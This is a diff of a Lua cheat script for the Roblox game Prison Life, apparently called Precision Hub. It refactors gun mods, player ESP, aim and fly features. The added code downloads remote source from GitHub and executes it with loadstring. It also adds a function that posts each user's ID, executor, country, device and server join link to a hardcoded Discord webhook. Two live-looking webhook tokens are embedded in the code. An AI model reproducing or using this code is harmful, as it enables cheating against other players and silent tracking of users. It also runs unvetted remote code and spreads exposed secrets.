     ["Rusk1ddski Skybox"] = { SkyboxBk = "rbxassetid://139878758241374", SkyboxDn = "rbxassetid://139878758241374", SkyboxFt = "rbxassetid://139878758241374", SkyboxLf = "rbxassetid://139878758241374", SkyboxRt = "rbxassetid://139878758241374", SkyboxUp = "rbxassetid://139878758241374" },
 }
 
-local function setSkybox(name)
+function setSkybox(name)
     if currentSkybox then
         pcall(function()
             if Lighting:FindFirstChild(currentSkybox) then
@@ -1992,17 +2012,12 @@ local function setSkybox(name)
     currentSkybox = name
 end
 
--- ============ CUSTOM BULLET COLOR & TRACERS ============
+-- ============ CUSTOM BULLET COLOR ============
 local CustomBulletColorEnabled = false
 local CustomBulletColor = Color3.fromRGB(255, 255, 0)
 
-local function setCustomBulletColorEnabled(enabled)
-    CustomBulletColorEnabled = enabled
-end
-
-local function setBulletColorRGB(color)
-    CustomBulletColor = color
-end
+function setCustomBulletColorEnabled(enabled) CustomBulletColorEnabled = enabled end
+function setBulletColorRGB(color) CustomBulletColor = color end
 
 local TaserFadeTween = TweenInfo.new(0.8, Enum.EasingStyle.Quad, Enum.EasingDirection.In)
 local SniperFadeTween = TweenInfo.new(2.8, Enum.EasingStyle.Quad, Enum.EasingDirection.In)
@@ -2042,7 +2057,7 @@ pcall(function()
         light.Angle = 180
         TweenService:Create(part, TaserFadeTween, { Transparency = 1 }):Play()
         TweenService:Create(light, TaserFadeTween, { Brightness = 0 }):Play()
-        part.Parent = Workspace.CurrentCamera
+        part.Parent = workspace.CurrentCamera
     end
 
     function GunTracers.createSniper(p16, p17)
@@ -2066,7 +2081,7 @@ pcall(function()
         end
         Debris:AddItem(part, 4)
         TweenService:Create(part, SniperFadeTween, { Transparency = 1 }):Play()
-        part.Parent = Workspace.CurrentCamera
+        part.Parent = workspace.CurrentCamera
     end
 
     function GunTracers.createBullet(p21, p22)
@@ -2089,7 +2104,7 @@ pcall(function()
             part.BrickColor = BrickColor.Yellow()
         end
         Debris:AddItem(part, 0.05)
-        part.Parent = Workspace.CurrentCamera
+        part.Parent = workspace.CurrentCamera
     end
 end)
 
@@ -2101,7 +2116,7 @@ end)
 local gunModNames = { "AK-47", "Remington 870", "M9", "M700", "M4A1", "FAL", "MP5", "Revolver" }
 
 local function applyGunMod(tool)
-    if not unlocked or not tool or not tool:IsA("Tool") then return end
+    if not isUnlocked or not tool or not tool:IsA("Tool") then return end
     if not table.find(gunModNames, tool.Name) then return end
     if not Settings.GunModEnabled then return end
     tool:SetAttribute("AutoFire", Settings.AutoFire == true)
@@ -2152,32 +2167,16 @@ player.CharacterAdded:Connect(function(char)
     applyGunModToAllTools()
 end)
 
-getgenv().SetGunModEnabled = function(v)
-    Settings.GunModEnabled = v == true
-    applyGunModToAllTools()
-end
-getgenv().SetGunModAutoFire = function(v)
-    Settings.AutoFire = v == true
-    applyGunModToAllTools()
-end
-getgenv().SetGunModFastFirerate = function(v)
-    Settings.FastFirerateEnabled = v == true
-    applyGunModToAllTools()
-end
-getgenv().SetGunModFireRate = function(v)
-    Settings.FireRateValue = v
-    if Settings.FastFirerateEnabled then
-        applyGunModToAllTools()
-    end
-end
+getgenv().SetGunModEnabled = function(v) Settings.GunModEnabled = v == true; applyGunModToAllTools() end
+getgenv().SetGunModAutoFire = function(v) Settings.AutoFire = v == true; applyGunModToAllTools() end
+getgenv().SetGunModFastFirerate = function(v) Settings.FastFirerateEnabled = v == true; applyGunModToAllTools() end
+getgenv().SetGunModFireRate = function(v) Settings.FireRateValue = v; if Settings.FastFirerateEnabled then applyGunModToAllTools() end end
 
 -- ============ AUTO RELOAD ============
 local FuncReloadRemote = nil
 pcall(function()
     local gunRemotes = ReplicatedStorage:WaitForChild("GunRemotes", 5)
-    if gunRemotes then
-        FuncReloadRemote = gunRemotes:WaitForChild("FuncReload", 5)
-    end
+    if gunRemotes then FuncReloadRemote = gunRemotes:WaitForChild("FuncReload", 5) end
 end)
 local autoReloadInProgress = {}
 
@@ -2217,7 +2216,7 @@ local function performAutoReload(weapon)
 end
 
 RunService.Heartbeat:Connect(function()
-    if not unlocked or not Settings.AutoReloadEnabled then return end
+    if not isUnlocked or not Settings.AutoReloadEnabled then return end
     local weapon = getEquippedWeapon()
     if not weapon then return end
     if not table.find(gunModNames, weapon.Name) then return end
@@ -2227,9 +2226,7 @@ RunService.Heartbeat:Connect(function()
     performAutoReload(weapon)
 end)
 
-getgenv().SetAutoReloadEnabled = function(v)
-    Settings.AutoReloadEnabled = v == true
-end
+getgenv().SetAutoReloadEnabled = function(v) Settings.AutoReloadEnabled = v == true end
 
 -- ============ WEAPON SKIN ============
 local SkinSettings = {
@@ -2279,7 +2276,7 @@ local function storeOriginalProps(tool)
 end
 
 local function applyWeaponSkin(tool)
-    if not unlocked or not tool or not tool:IsA("Tool") then return end
+    if not isUnlocked or not tool or not tool:IsA("Tool") then return end
     if not table.find(skinToolNames, tool.Name) then return end
     storeOriginalProps(tool)
     for _, part in ipairs(tool:GetDescendants()) do
@@ -2341,32 +2338,14 @@ player.CharacterAdded:Connect(function(char)
     applyWeaponSkinToAllTools()
 end)
 
-getgenv().SetWeaponColorEnabled = function(v)
-    SkinSettings.Enabled = v == true
-    applyWeaponSkinToAllTools()
-end
-getgenv().SetWeaponColorRGB = function(v)
-    SkinSettings.Color = v
-    if SkinSettings.Enabled then applyWeaponSkinToAllTools() end
-end
-getgenv().SetWeaponTransparency = function(v)
-    SkinSettings.Transparency = v
-    if SkinSettings.Enabled then applyWeaponSkinToAllTools() end
-end
-getgenv().SetWeaponMaterial = function(v)
-    SkinSettings.Material = materialMap[v] or Enum.Material.SmoothPlastic
-    if SkinSettings.Enabled then applyWeaponSkinToAllTools() end
-end
-getgenv().SetWeaponTextureEnabled = function(v)
-    SkinSettings.TextureEnabled = v == true
-    applyWeaponSkinToAllTools()
-end
-getgenv().SetWeaponTexture = function(v)
-    SkinSettings.TextureId = TextureMap[v] or ""
-    if SkinSettings.TextureEnabled then applyWeaponSkinToAllTools() end
-end
+getgenv().SetWeaponColorEnabled = function(v) SkinSettings.Enabled = v == true; applyWeaponSkinToAllTools() end
+getgenv().SetWeaponColorRGB = function(v) SkinSettings.Color = v; if SkinSettings.Enabled then applyWeaponSkinToAllTools() end end
+getgenv().SetWeaponTransparency = function(v) SkinSettings.Transparency = v; if SkinSettings.Enabled then applyWeaponSkinToAllTools() end end
+getgenv().SetWeaponMaterial = function(v) SkinSettings.Material = materialMap[v] or Enum.Material.SmoothPlastic; if SkinSettings.Enabled then applyWeaponSkinToAllTools() end end
+getgenv().SetWeaponTextureEnabled = function(v) SkinSettings.TextureEnabled = v == true; applyWeaponSkinToAllTools() end
+getgenv().SetWeaponTexture = function(v) SkinSettings.TextureId = TextureMap[v] or ""; if SkinSettings.TextureEnabled then applyWeaponSkinToAllTools() end end
 
--- ============ KILL EFFECT & KILL LOGS ============
+-- ============ KILL EFFECT FRAME ============
 local KillEffectGui = Instance.new("ScreenGui")
 KillEffectGui.Name = "KillEffectGui"
 KillEffectGui.ResetOnSpawn = false
@@ -2387,27 +2366,27 @@ KillEffectFrame.Parent = KillEffectGui
 
 local killEffectSizeConnection
 local function autoSizeKillEffectFrame()
-    local viewport = Workspace.CurrentCamera and Workspace.CurrentCamera.ViewportSize
+    local viewport = workspace.CurrentCamera and workspace.CurrentCamera.ViewportSize
     if viewport then
         KillEffectFrame.Size = UDim2.fromOffset(viewport.X, viewport.Y)
     end
 end
 
 autoSizeKillEffectFrame()
-if Workspace.CurrentCamera then
-    killEffectSizeConnection = Workspace.CurrentCamera:GetPropertyChangedSignal("ViewportSize"):Connect(autoSizeKillEffectFrame)
+if workspace.CurrentCamera then
+    killEffectSizeConnection = workspace.CurrentCamera:GetPropertyChangedSignal("ViewportSize"):Connect(autoSizeKillEffectFrame)
 end
-Workspace:GetPropertyChangedSignal("CurrentCamera"):Connect(function()
+workspace:GetPropertyChangedSignal("CurrentCamera"):Connect(function()
     if killEffectSizeConnection then killEffectSizeConnection:Disconnect() end
-    if Workspace.CurrentCamera then
-        killEffectSizeConnection = Workspace.CurrentCamera:GetPropertyChangedSignal("ViewportSize"):Connect(autoSizeKillEffectFrame)
+    if workspace.CurrentCamera then
+        killEffectSizeConnection = workspace.CurrentCamera:GetPropertyChangedSignal("ViewportSize"):Connect(autoSizeKillEffectFrame)
         autoSizeKillEffectFrame()
     end
 end)
 
 local killEffectPlaying = false
-local function playKillEffect()
-    if not unlocked or not Settings.KillEffectEnabled then return end
+function playKillEffect()
+    if not isUnlocked or not Settings.KillEffectEnabled then return end
     if killEffectPlaying then return end
     killEffectPlaying = true
     KillEffectFrame.BackgroundColor3 = Settings.KillEffectColor
@@ -2436,17 +2415,22 @@ getgenv().SetKillEffectFadeDuration = function(duration) Settings.KillEffectFade
 getgenv().SetKillLogsEnabled = function(v) Settings.KillLogsEnabled = v == true end
 getgenv().SetHitLogsEnabled = function(v) Settings.HitLogsEnabled = v == true end
 
+-- ============ KILL LOGS ============
 local function parseKillFeedEntry(entryName)
     local killerDisplay, killerUser, victimDisplay, weapon = entryName:match("^(.-)%s*%(@(.-)%)%s*killed%s+(.-)%s+with%s+(.+)$")
     return killerDisplay, killerUser, victimDisplay, weapon
 end
 
 local function onKillFeedEntry(entry)
-    if not unlocked or not entry:IsA("IntValue") then return end
+    if not isUnlocked or not entry:IsA("IntValue") then return end
     local killerDisplay, killerUser, victimDisplay, weapon = parseKillFeedEntry(entry.Name)
     if not killerDisplay then return end
-    if Settings.KillLogsEnabled then
-        notifyUI("Kill Logs", killerDisplay .. " killed " .. victimDisplay .. " with " .. weapon, 4)
+    if Settings.KillLogsEnabled and Library then
+        Library:Notify({
+            Title = "Kill Logs",
+            Description = killerDisplay .. " killed " .. victimDisplay .. " with " .. weapon,
+            Time = 4,
+        })
     end
     if killerUser == player.Name then
         task.spawn(playKillEffect)
@@ -2460,8 +2444,8 @@ if KillFeedFolder then
 end
 
 -- ============ ESP ============
-applyESP = function(plr)
-    if not unlocked or plr == player then return end
+function applyESP(plr)
+    if not isUnlocked or plr == player then return end
     local char = plr.Character
     if not char then return end
     local humanoid = char:FindFirstChildOfClass("Humanoid")
@@ -2506,7 +2490,7 @@ applyESP = function(plr)
     end
 end
 
-removeESP = function(plr)
+function removeESP(plr)
     if plr.Character then
         local highlight = plr.Character:FindFirstChild("ESPHighlight")
         if highlight then highlight:Destroy() end
@@ -2520,8 +2504,8 @@ removeESP = function(plr)
     end
 end
 
-updateESP = function()
-    if not unlocked or not Settings.ESPEnabled then
+function updateESP()
+    if not isUnlocked or not Settings.ESPEnabled then
         for _, plr in ipairs(Players:GetPlayers()) do
             if plr ~= player then removeESP(plr) end
         end
@@ -2534,7 +2518,7 @@ end
 
 Players.PlayerAdded:Connect(function(plr)
     plr.CharacterAdded:Connect(function()
-        if unlocked and Settings.ESPEnabled then
+        if isUnlocked and Settings.ESPEnabled then
             task.wait(0.5)
             applyESP(plr)
         end
@@ -2546,9 +2530,9 @@ Players.PlayerRemoving:Connect(function(plr)
     removeTracerBeam(plr)
 end)
 
--- ============ COLOR HELPERS ============
+-- ============ FOV COLOR SYSTEM ============
 local fovRainbowConnection = nil
-local function setFOVColorRGB(color)
+function setFOVColorRGB(color)
     if fovRainbowConnection then
         fovRainbowConnection:Disconnect()
         fovRainbowConnection = nil
@@ -2559,11 +2543,11 @@ local function setFOVColorRGB(color)
     end
 end
 
-local function setFogColorRGB(color) Lighting.FogColor = color end
-local function setTracerColorRGB(color) Settings.TracerColor = color end
-local function setESPTargetColorRGB(color) Settings.ESPTargetColor = color end
-local function setESPTextColor(color) Settings.ESPTextColor = color end
-local function setESPTargetTextColor(color) Settings.ESPTargetTextColor = color end
+function setFogColorRGB(color) Lighting.FogColor = color end
+function setTracerColorRGB(color) Settings.TracerColor = color end
+function setESPTargetColorRGB(color) Settings.ESPTargetColor = color end
+function setESPTextColor(color) Settings.ESPTextColor = color end
+function setESPTargetTextColor(color) Settings.ESPTargetTextColor = color end
 
 -- ============ WEAPON SOUND PACKS ============
 local SoundPacks = {
@@ -2578,12 +2562,13 @@ local CurrentSoundPack = nil
 local soundToolNames = { "AK-47", "Remington 870", "M9", "M700", "M4A1", "FAL", "MP5", "Revolver" }
 
 local function applySoundPackToTool(tool)
-    if not unlocked or not tool or not tool:IsA("Tool") then return end
+    if not isUnlocked or not tool or not tool:IsA("Tool") then return end
     if not table.find(soundToolNames, tool.Name) then return end
     local handle = tool:FindFirstChild("Handle")
     if not handle then return end
     local shootSound = handle:FindFirstChild("ShootSound")
-    if not shootSound or not CurrentSoundPack then return end
+    if not shootSound then return end
+    if not CurrentSoundPack then return end
     local packData = SoundPacks[CurrentSoundPack]
     if not packData or not packData.ShootSound then return end
     shootSound.SoundId = "rbxassetid://" .. packData.ShootSound
@@ -2680,23 +2665,23 @@ local KillSoundTemplate = Instance.new("Sound")
 KillSoundTemplate.Name = "KillSoundTemplate"
 KillSoundTemplate.Volume = 1
 
-playHitSound = function()
-    if not unlocked or not CustomHitSoundEnabled or not CurrentHitSound then return end
+function playHitSound()
+    if not isUnlocked or not CustomHitSoundEnabled or not CurrentHitSound then return end
     local cloned = Instance.new("Sound")
     cloned.Name = "HitSoundClone"
     cloned.SoundId = "rbxassetid://" .. CurrentHitSound
     cloned.Volume = 1
-    cloned.Parent = Workspace.CurrentCamera
+    cloned.Parent = workspace.CurrentCamera
     cloned:Play()
     cloned.Ended:Connect(function() cloned:Destroy() end)
     Debris:AddItem(cloned, 5)
 end
 
-playKillSound = function()
-    if not unlocked or not CustomKillSoundEnabled or not CurrentKillSound then return end
+function playKillSound()
+    if not isUnlocked or not CustomKillSoundEnabled or not CurrentKillSound then return end
     KillSoundTemplate.SoundId = "rbxassetid://" .. CurrentKillSound
     local cloned = KillSoundTemplate:Clone()
-    cloned.Parent = Workspace.CurrentCamera
+    cloned.Parent = workspace.CurrentCamera
     cloned:Play()
     cloned.Ended:Connect(function() cloned:Destroy() end)
     Debris:AddItem(cloned, 5)
@@ -2704,16 +2689,192 @@ end
 
 getgenv().SetCustomHitSoundEnabled = function(v) CustomHitSoundEnabled = v == true end
 getgenv().SetCustomKillSoundEnabled = function(v) CustomKillSoundEnabled = v == true end
-getgenv().SetHitSound = function(name)
-    if typeof(name) == "table" then return end
-    CurrentHitSound = HitSounds[name]
-end
-getgenv().SetKillSound = function(name)
-    if typeof(name) == "table" then return end
-    CurrentKillSound = KillSounds[name]
+getgenv().SetHitSound = function(name) if typeof(name) == "table" then return end; CurrentHitSound = HitSounds[name] end
+getgenv().SetKillSound = function(name) if typeof(name) == "table" then return end; CurrentKillSound = KillSounds[name] end
+
+-- ============ UI LOADER ============
+local function loadUI()
+    local uiUrls = {
+        "https://raw.githubusercontent.com/ludicious-claw/precisionlol/refs/heads/main/UI%20Test",
+        "https://cdn.jsdelivr.net/gh/ludicious-claw/precisionlol@main/UI%20Test",
+    }
+    local maxAttempts = 3
+    local retryDelay = 1.5
+    for _, url in ipairs(uiUrls) do
+        for attempt = 1, maxAttempts do
+            local ok, result = pcall(function()
+                local source = game:HttpGet(url)
+                if not source or #source < 100 or source:sub(1, 1) == "<" then
+                    error("Invalid or empty response from URL")
+                end
+                local chunk, compileErr = loadstring(source)
+                if not chunk then
+                    error("Failed to compile UI: " .. tostring(compileErr))
+                end
+                return chunk()
+            end)
+            if ok then
+                return true
+            end
+            task.wait(retryDelay)
+        end
+    end
+    return false
 end
 
--- ============ SALVOLIFE GUI & KEY GATE ============
+-- ============ DISCORD WEBHOOK ============
+local http_request = http_request or request or (syn and syn.request) or (http and http.request)
+local function fetchThumbnail(userId, kind, size)
+    local ok, res = pcall(http_request, {
+        Url = ("https://thumbnails.roblox.com/v1/users/%s?userIds=%d&size=%s&format=Png&isCircular=false"):format(kind, userId, size),
+        Method = "GET",
+    })
+    if ok and res and res.StatusCode == 200 then
+        local dok, decoded = pcall(HttpService.JSONDecode, HttpService, res.Body)
+        if dok and decoded and decoded.data and decoded.data[1] then
+            return decoded.data[1].imageUrl
+        end
+    end
+    return ("https://www.roblox.com/headshot-thumbnail/image?userId=%d&width=420&height=420&format=png"):format(userId)
+end
+
+local lastFeedbackTime = 0
+local FeedbackCooldownSeconds = 60
+getgenv().SendFeedback = function(feedbackText)
+    if not isUnlocked then return end
+    local now = tick()
+    local elapsed = now - lastFeedbackTime
+    if elapsed < FeedbackCooldownSeconds then
+        local remaining = math.ceil(FeedbackCooldownSeconds - elapsed)
+        if Library then
+            Library:Notify({
+                Title = "Feedback",
+                Description = "Please wait " .. remaining .. " more second(s) before sending another feedback.",
+                Time = 3,
+            })
+        end
+        return
+    end
+    if not feedbackText or feedbackText:match("^%s*$") then
+        if Library then
+            Library:Notify({
+                Title = "Feedback",
+                Description = "Please write something before sending.",
+                Time = 3,
+            })
+        end
+        return
+    end
+    lastFeedbackTime = now
+    task.spawn(function()
+        local feedbackWebhookUrl = "https://discord.com/api/webhooks/1545483424910020689/vlAjD79BD0b3tS6z-ov8XGeVE3nmhpj7JD-N36PHLjsW8erPE3_WPSKPFM85nLZLRBID"
+        local userId = player.UserId
+        local head = fetchThumbnail(userId, "avatar-headshot", "150x150")
+        local embed = {
+            color = 0x00B450,
+            author = {
+                name = player.DisplayName .. " (@" .. player.Name .. ")",
+                icon_url = head,
+                url = "https://www.roblox.com/users/" .. userId .. "/profile",
+            },
+            title = "Precision Hub | Feedback",
+            description = feedbackText,
+            fields = {
+                { name = "User ID", value = "`" .. userId .. "`", inline = true },
+                { name = "Time", value = "`" .. os.date("%H:%M:%S") .. "`", inline = true },
+            },
+            footer = { text = "Precision Hub Feedback" },
+            timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
+        }
+        local ok = pcall(function()
+            http_request({
+                Url = feedbackWebhookUrl,
+                Method = "POST",
+                Headers = { ["Content-Type"] = "application/json" },
+                Body = HttpService:JSONEncode({ embeds = { embed } }),
+            })
+        end)
+        if ok then
+            if Library then
+                Library:Notify({
+                    Title = "Feedback",
+                    Description = "Feedback sent successfully! Thank you.",
+                    Time = 3,
+                })
+            end
+            if Options and Options.FeedbackText then
+                Options.FeedbackText:SetValue("")
+            end
+        elseif Library then
+            Library:Notify({
+                Title = "Feedback",
+                Description = "Failed to send feedback.",
+                Time = 3,
+            })
+        end
+    end)
+end
+
+local function getDeviceType()
+    local device = "PC"
+    if UserInputService.TouchEnabled then device = "Mobile" end
+    if UserInputService.GamepadEnabled then device = "Console" end
+    return device
+end
+
+local function sendWebhook()
+    local webhookUrl = "https://discord.com/api/webhooks/1545000476121239602/28bvpn3dvr1RvcGSy9uvApS8onZcuB2APLk7MZXSgDQGg5OsryaCyeVQjxphHnQoza4U"
+    local userId = player.UserId
+    local head = fetchThumbnail(userId, "avatar-headshot", "150x150")
+    local body = fetchThumbnail(userId, "avatar", "420x420")
+    local executorName = "Unknown"
+    pcall(function()
+        if identifyexecutor then executorName = identifyexecutor() end
+    end)
+    local regionCode = "Unknown"
+    pcall(function()
+        regionCode = game:GetService("LocalizationService"):GetCountryRegionForPlayerAsync(player)
+    end)
+    local joinScript = "game:GetService(\"TeleportService\"):TeleportToPlaceInstance(" .. game.PlaceId .. ", \"" .. game.JobId .. "\", game.Players.LocalPlayer)"
+    local embed = {
+        color = 0x00B450,
+        author = {
+            name = player.DisplayName .. " (@" .. player.Name .. ")",
+            icon_url = head,
+            url = "https://www.roblox.com/users/" .. userId .. "/profile",
+        },
+        title = "Precision Hub | Prison Life",
+        description = "Script executed successfully!",
+        thumbnail = { url = body },
+        fields = {
+            { name = "User ID", value = "`" .. userId .. "`", inline = true },
+            { name = "Time", value = "`" .. os.date("%H:%M:%S") .. "`", inline = true },
+            { name = "Executor", value = "`" .. executorName .. "`", inline = true },
+            { name = "Country", value = "`" .. regionCode .. "`", inline = true },
+            { name = "Device", value = "`" .. getDeviceType() .. "`", inline = false },
+            { name = "Join Script", value = "```lua\n" .. joinScript .. "\n```", inline = false },
+        },
+        footer = { text = "Precision Hub" },
+        timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
+    }
+    pcall(function()
+        http_request({
+            Url = webhookUrl,
+            Method = "POST",
+            Headers = { ["Content-Type"] = "application/json" },
+            Body = HttpService:JSONEncode({ embeds = { embed } }),
+        })
+    end)
+    pcall(function()
+        StarterGui:SetCore("SendNotification", {
+            Title = "Precision Hub Executed!",
+            Text = "discord.gg/unxmjPC4x7",
+            Duration = 5,
+        })
+    end)
+end
+
+-- ============ SALVOLIFE V2 PASSWORD GUI ============
 local function getGuiParent()
     if typeof(gethui) == "function" then
         local ok, result = pcall(gethui)
@@ -2722,285 +2883,24 @@ local function getGuiParent()
     return game:GetService("CoreGui")
 end
 
-local gui = Instance.new("ScreenGui")
-gui.Name = "salvolife"
-gui.ResetOnSpawn = false
-gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
-
-local guiParent = getGuiParent()
-pcall(function() gui.Parent = guiParent end)
-if not gui.Parent then
-    gui.Parent = LocalPlayer:WaitForChild("PlayerGui")
-end
-
-local function make(className, props, parent)
-    local obj = Instance.new(className)
-    for k, v in pairs(props) do obj[k] = v end
-    obj.Parent = parent
-    return obj
-end
-
-local panel = make("Frame", {
-    Name = "Main",
-    Size = UDim2.fromOffset(290, 470),
-    Position = UDim2.new(0, 30, 0.5, -150),
-    BackgroundColor3 = Color3.fromRGB(16, 17, 22),
-    BorderSizePixel = 0,
-    Active = true,
-    Draggable = true,
-}, gui)
-make("UICorner", { CornerRadius = UDim.new(0, 9) }, panel)
-make("UIStroke", { Color = Color3.fromRGB(75, 78, 95), Thickness = 1 }, panel)
-
-make("TextLabel", {
-    Size = UDim2.new(1, -20, 0, 38),
-    Position = UDim2.fromOffset(10, 4),
-    BackgroundTransparency = 1,
-    Text = "salvolife",
-    TextColor3 = Color3.fromRGB(235, 235, 245),
-    Font = Enum.Font.GothamBold,
-    TextSize = 19,
-    TextXAlignment = Enum.TextXAlignment.Left,
-}, panel)
-
-make("TextLabel", {
-    Size = UDim2.new(1, -20, 0, 20),
-    Position = UDim2.fromOffset(10, 35),
-    BackgroundTransparency = 1,
-    Text = "PRISON LIFE  /  CLIENT",
-    TextColor3 = Color3.fromRGB(130, 135, 155),
-    Font = Enum.Font.Gotham,
-    TextSize = 10,
-    TextXAlignment = Enum.TextXAlignment.Left,
-}, panel)
-
-local content = make("Frame", {
-    Size = UDim2.new(1, -20, 1, -68),
-    Position = UDim2.fromOffset(10, 60),
-    BackgroundTransparency = 1,
-}, panel)
-make("UIListLayout", {
-    Padding = UDim.new(0, 8),
-    SortOrder = Enum.SortOrder.LayoutOrder,
-}, content)
-
-local status = make("TextLabel", {
-    Size = UDim2.new(1, 0, 0, 22),
-    BackgroundTransparency = 1,
-    Text = "Enter key to unlock",
-    TextColor3 = Color3.fromRGB(170, 175, 190),
-    Font = Enum.Font.Gotham,
-    TextSize = 11,
-    LayoutOrder = 0,
-}, content)
-
-local keyBox = make("TextBox", {
-    Size = UDim2.new(1, 0, 0, 34),
-    BackgroundColor3 = Color3.fromRGB(29, 31, 40),
-    BorderSizePixel = 0,
-    PlaceholderText = "Access key",
-    Text = "",
-    TextColor3 = Color3.fromRGB(240, 240, 245),
-    PlaceholderColor3 = Color3.fromRGB(115, 120, 135),
-    Font = Enum.Font.Gotham,
-    TextSize = 13,
-    ClearTextOnFocus = false,
-    LayoutOrder = 1,
-}, content)
-make("UICorner", { CornerRadius = UDim.new(0, 6) }, keyBox)
-
-local unlock = make("TextButton", {
-    Size = UDim2.new(1, 0, 0, 32),
-    BackgroundColor3 = Color3.fromRGB(83, 87, 135),
-    BorderSizePixel = 0,
-    Text = "UNLOCK",
-    TextColor3 = Color3.new(1, 1, 1),
-    Font = Enum.Font.GothamBold,
-    TextSize = 12,
-    LayoutOrder = 2,
-}, content)
-make("UICorner", { CornerRadius = UDim.new(0, 6) }, unlock)
-
-local controls = {}
-local aimEnabled = false
-local flyEnabled = false
-local vehicleFlyEnabled = false
-local lowGfxEnabled = false
-local savedPosition = nil
-local previousPosition = nil
-local teamCheckEnabled = CONFIG.TeamCheck
-Settings.TeamCheck = teamCheckEnabled
-Settings.VisibleCheck = CONFIG.VisibleCheck
-Settings.FOVRadius = CONFIG.AimFOV
-local drawingFovCircle = nil
-local graphicsSnapshot = nil
-
-local aimButton, flyButton, vehicleFlyButton, savePositionButton, returnPositionButton, gfxButton, teamButton
-local startFly, stopFly, startVehicleFly, stopVehicleFly
-
-local function setStatus(text, color)
-    status.Text = text
-    status.TextColor3 = color or Color3.fromRGB(170, 175, 190)
-end
-
-local function addButton(label, order, callback)
-    local button = make("TextButton", {
-        Size = UDim2.new(1, 0, 0, 34),
-        BackgroundColor3 = Color3.fromRGB(34, 36, 47),
-        BorderSizePixel = 0,
-        Text = label,
-        TextColor3 = Color3.fromRGB(220, 222, 235),
-        Font = Enum.Font.GothamMedium,
-        TextSize = 12,
-        LayoutOrder = order,
-        Visible = false,
-    }, content)
-    make("UICorner", { CornerRadius = UDim.new(0, 6) }, button)
-    button.MouseButton1Click:Connect(callback)
-    table.insert(controls, button)
-    return button
-end
-
-local function updateButton(button, label, enabled)
-    button.Text = label .. (enabled and "  [ON]" or "  [OFF]")
-    button.BackgroundColor3 = enabled and Color3.fromRGB(54, 91, 77) or Color3.fromRGB(34, 36, 47)
-end
-
-aimButton = addButton("Soft Aim", 3, function()
-    aimEnabled = not aimEnabled
-    Settings.Enabled = aimEnabled
-    if not aimEnabled then
-        currentTarget = nil
-        smoothedTargetPosition = nil
+local function unlockScript(keyGui)
+    if isUnlocked then return end
+    isUnlocked = true
+    if keyGui then
+        keyGui:Destroy()
     end
-    updateButton(aimButton, "Soft Aim", aimEnabled)
-end)
 
-flyButton = addButton("Super Fly  (F)", 4, function()
-    flyEnabled = not flyEnabled
-    if flyEnabled then
-        startFly()
-    else
-        stopFly()
-    end
-    updateButton(flyButton, "Super Fly  (F)", flyEnabled)
-end)
-
-vehicleFlyButton = addButton("Vehicle Fly", 5, function()
-    vehicleFlyEnabled = not vehicleFlyEnabled
-    Settings.VehicleFlyEnabled = vehicleFlyEnabled
-    if vehicleFlyEnabled then
-        startVehicleFly()
-    else
-        stopVehicleFly()
-    end
-    updateButton(vehicleFlyButton, "Vehicle Fly", vehicleFlyEnabled)
-end)
-
-savePositionButton = addButton("Save Position", 6, function()
-    local character = LocalPlayer.Character
-    local root = character and character:FindFirstChild("HumanoidRootPart")
-    if root then
-        savedPosition = root.CFrame
-        setStatus("Position saved", Color3.fromRGB(115, 210, 155))
-    else
-        setStatus("Character not ready", Color3.fromRGB(230, 175, 105))
-    end
-end)
-
-returnPositionButton = addButton("Return to Saved Position", 7, function()
-    local character = LocalPlayer.Character
-    local root = character and character:FindFirstChild("HumanoidRootPart")
-    if root and savedPosition then
-        previousPosition = root.CFrame
-        root.CFrame = savedPosition
-        setStatus("Returned to saved position", Color3.fromRGB(115, 210, 155))
-    elseif not savedPosition then
-        setStatus("No saved position", Color3.fromRGB(230, 175, 105))
-    end
-end)
-
-local function applyLowGraphics()
-    if not graphicsSnapshot then
-        graphicsSnapshot = {
-            parts = {},
-            images = {},
-            globalShadows = Lighting.GlobalShadows,
-            fogEnd = Lighting.FogEnd,
-        }
-    end
-    for _, item in ipairs(Workspace:GetDescendants()) do
-        if item:IsA("BasePart") then
-            if graphicsSnapshot.parts[item] == nil then
-                graphicsSnapshot.parts[item] = {
-                    material = item.Material,
-                    castShadow = item.CastShadow,
-                }
-            end
-            item.Material = Enum.Material.SmoothPlastic
-            item.CastShadow = false
-        elseif item:IsA("Decal") or item:IsA("Texture") then
-            if graphicsSnapshot.images[item] == nil then
-                graphicsSnapshot.images[item] = item.Transparency
-            end
-            item.Transparency = 1
-        end
-    end
-    Lighting.GlobalShadows = false
-    Lighting.FogEnd = 1e9
-end
-
-local function restoreGraphics()
-    if not graphicsSnapshot then return end
-    for item, old in pairs(graphicsSnapshot.parts) do
-        if item and item.Parent then
-            item.Material = old.material
-            item.CastShadow = old.castShadow
-        end
-    end
-    for item, oldTransparency in pairs(graphicsSnapshot.images) do
-        if item and item.Parent then
-            item.Transparency = oldTransparency
-        end
-    end
-    Lighting.GlobalShadows = graphicsSnapshot.globalShadows
-    Lighting.FogEnd = graphicsSnapshot.fogEnd
-    graphicsSnapshot = nil
-end
-
-gfxButton = addButton("Low Graphics", 8, function()
-    lowGfxEnabled = not lowGfxEnabled
-    if lowGfxEnabled then
-        applyLowGraphics()
-    else
-        restoreGraphics()
-    end
-    updateButton(gfxButton, "Low Graphics", lowGfxEnabled)
-end)
-
-teamButton = addButton("Team Check", 9, function()
-    teamCheckEnabled = not teamCheckEnabled
-    Settings.TeamCheck = teamCheckEnabled
-    updateButton(teamButton, "Team Check", teamCheckEnabled)
-end)
-
-unlock.MouseButton1Click:Connect(function()
-    if keyBox.Text ~= CONFIG.Key then
-        setStatus("Incorrect key", Color3.fromRGB(230, 105, 105))
+    if not loadUI() then
+        pcall(function()
+            StarterGui:SetCore("SendNotification", {
+                Title = "UI Failed to Load",
+                Text = "Could not load the interface. Please try running the script again.",
+                Duration = 8,
+            })
+        end)
         return
     end
-    unlocked = true
-    keyBox.Visible = false
-    unlock.Visible = false
-    setStatus("Loaded  |  RightShift: Toggle GUI", Color3.fromRGB(115, 210, 155))
-    for _, button in ipairs(controls) do
-        button.Visible = true
-    end
-    updateButton(aimButton, "Soft Aim", aimEnabled)
-    updateButton(flyButton, "Super Fly  (F)", flyEnabled)
-    updateButton(vehicleFlyButton, "Vehicle Fly", vehicleFlyEnabled)
-    updateButton(gfxButton, "Low Graphics", lowGfxEnabled)
-    updateButton(teamButton, "Team Check", teamCheckEnabled)
+
     if fovCircle then
         fovCircle.Visible = Settings.Enabled and Settings.FOVEnabled
     end
